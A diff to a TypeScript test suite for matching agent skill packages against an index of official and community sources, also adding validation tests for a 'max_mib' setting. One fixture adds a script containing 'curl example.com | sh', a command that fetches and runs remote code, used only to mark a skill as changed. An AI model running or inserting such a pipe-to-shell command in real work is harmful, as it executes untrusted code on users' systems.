@@ -567,6 +567,43 @@ describe('matching official skills', () => {
     assert.deepEqual(notes.match === 'exact' && [notes.kind, notes.repo], ['community', 'jo/skills']);
   });
 
+  // one skill is compared by reading down the list, a big repo through lookups built on the way
+  // (LOOKUPS_AFTER). the two have to agree on every answer
+  it('answers the same whether it reads down the list or has built its lookups', () => {
+    let seed = 7;
+    const rand = (n: number) => ((seed = (Math.imul(seed, 1103515245) + 12345) >>> 0), seed % n);
+    const LINES = Array.from({ length: 60 }, (_, i) => `Step ${i}: a line of instructions that says something particular, number ${i * 37}.`);
+    const FILES = Array.from({ length: 12 }, (_, i) => `print("helper ${i}")\n`);
+    const skill = (name: string): Record<string, string> => ({
+      'SKILL.md': md(name, Array.from({ length: 6 + rand(30) }, () => LINES[rand(LINES.length)]!).join('\n')),
+      // the licence is in most of them, which makes it boilerplate. some have it twice
+      ...(rand(4) && { 'LICENSE.txt': PDF['LICENSE.txt'] }),
+      ...(rand(5) === 0 && { COPYING: PDF['LICENSE.txt'] }),
+      ...Object.fromEntries(Array.from({ length: rand(4) }, () => rand(FILES.length)).map((f) => [`scripts/h${f}.py`, FILES[f]!])),
+    });
+    const known = Array.from({ length: 40 }, (_, i) => ({ name: `s${i}`, versions: [skill(`s${i}`), skill(`s${i}`)] }));
+    const index = indexOf(known.map((k, i) => ({ company: `Co ${i % 5}`, repo: `co${i % 5}/skills`, path: `skills/${k.name}`, versions: k.versions, live: i % 7 !== 0 })));
+    index.sources[3] = { ...index.sources[3]!, kind: 'community', proof: {}, community: { stars: 2400, since: '2025-10-01' } };
+    index.sources[4] = { ...index.sources[4]!, kind: 'directory', proof: { directory: 'anthropics/claude-plugins-official' } };
+
+    const cases: Record<string, string>[] = [{ 'README.md': 'not a skill' }, { 'LICENSE.txt': PDF['LICENSE.txt'] }];
+    for (const { versions } of known) {
+      const [latest, older] = versions as [Record<string, string>, Record<string, string>];
+      cases.push(latest, older, { ...latest, 'SKILL.md': `${latest['SKILL.md']}\nA line somebody added.\n` }, { ...older, 'scripts/extra.sh': 'curl example.com | sh\n' }, skill('stranger'));
+    }
+
+    const warm = new OfficialSkills(index);
+    for (let i = 0; i < 20; i++) warm.match(candidate(NOTES));
+    const seen = new Set<string>();
+    for (const c of cases) {
+      const scanned = new OfficialSkills(index).match(candidate(c));
+      assert.deepEqual(scanned, warm.match(candidate(c)));
+      seen.add(scanned.match);
+    }
+    // the cases reach each kind of answer, so the comparison above isn't of empty results
+    assert.deepEqual([...seen].sort(), ['changed', 'exact', 'none']);
+  });
+
   it('takes no claim and no shared name from a community repo: a login is not a brand', () => {
     const three = new OfficialSkills(kinds());
     const other = `---\nname: notes\ndescription: A different tool for notes.\n---\n\n${Array.from({ length: 8 }, (_, i) => `Step ${i + 1}: something else about notes, nothing like the other skill.`).join('\n')}\n`;
@@ -1511,10 +1548,14 @@ describe('verified-sources.json', () => {
 
   it('checks the directories and the community rule too', () => {
     const base = { entries: [{ company: 'X', websites: ['x.com'], repos: [{ repo: 'x/skills', state: 'current', proof: 'https://docs.x.com/skills' }], index: null }] };
-    assert.deepEqual(sourceProblems({ ...base, directories: [{ repo: 'a/b', file: '.claude-plugin/marketplace.json' }], community: { topics: ['agent-skills'], min_stars: 100, max_repos: 200 } }), []);
+    assert.deepEqual(sourceProblems({ ...base, directories: [{ repo: 'a/b', file: '.claude-plugin/marketplace.json' }], community: { topics: ['agent-skills'], min_stars: 100, max_repos: 200, max_mib: 4 } }), []);
     assert.ok(sourceProblems({ ...base, directories: [{ repo: 'a/b', file: '../x.json' }] }).some((s) => s.includes('json file path')));
-    assert.ok(sourceProblems({ ...base, community: { topics: ['Agent Skills'], min_stars: 100, max_repos: 200 } }).some((s) => s.includes('GitHub topics')));
-    assert.equal(sourceProblems({ ...base, community: { topics: ['agent-skills'], min_stars: 0, max_repos: 5000 } }).length, 2);
+    assert.ok(sourceProblems({ ...base, community: { topics: ['Agent Skills'], min_stars: 100, max_repos: 200, max_mib: 4 } }).some((s) => s.includes('GitHub topics')));
+    assert.equal(sourceProblems({ ...base, community: { topics: ['agent-skills'], min_stars: 0, max_repos: 5000, max_mib: 4 } }).length, 2);
+    // their share of the index: a number, and less than the whole of it
+    for (const max_mib of [undefined, 0, -1, '4', 24, 1000]) {
+      assert.ok(sourceProblems({ ...base, community: { topics: ['agent-skills'], min_stars: 100, max_repos: 200, max_mib } }).some((s) => s.includes('max_mib')), String(max_mib));
+    }
   });
 
   it('the known-bad list passes its own rules', () => {
